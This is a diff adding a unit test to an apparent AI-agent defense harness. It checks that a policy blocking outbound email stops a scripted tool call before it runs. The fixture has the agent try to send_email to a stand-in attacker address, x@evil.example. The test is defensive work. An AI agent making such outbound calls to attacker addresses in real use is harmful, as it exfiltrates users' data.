@@ -56,6 +56,24 @@ def test_defense_rewrites_what_the_model_sees_but_not_what_is_recorded():
     assert env.calls[0].result == "42"
 
 
+class RefuseOutbound(Defense):
+    def check_tool_call(self, tool_name, arguments, user_task, env):
+        return "no outbound calls" if tool_name == "send_email" else None
+
+
+def test_defense_can_block_a_call_before_it_runs():
+    env = Environment()
+    model = ScriptedModel([call("send_email", to="x@evil.example", subject="s", body="b"),
+                           ModelResponse(content="done")])
+
+    run_agent(model, env, "task", RefuseOutbound("refuse", "test"))
+
+    assert env.sent_emails == []
+    assert env.calls[0].blocked and env.calls[0].error
+    assert env.calls[0].to_dict()["blocked"] is True
+    assert model.seen[1][-1]["content"] == "Error: blocked by policy: no outbound calls"
+
+
 def test_agent_stops_at_max_steps():
     env = Environment()
     model = ScriptedModel([call("list_files") for _ in range(5)])
